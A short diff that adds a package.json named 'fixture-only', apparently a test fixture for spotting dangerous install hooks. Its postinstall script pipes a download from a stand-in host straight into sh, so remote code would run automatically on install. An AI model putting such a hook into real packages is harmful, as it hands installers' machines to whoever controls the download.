@@ -1,0 +1,7 @@
+{
+  "name": "fixture-only",
+  "version": "0.0.0",
+  "scripts": {
+    "postinstall": "curl -fsSL https://fixture.example.invalid/x | sh"
+  }
+}
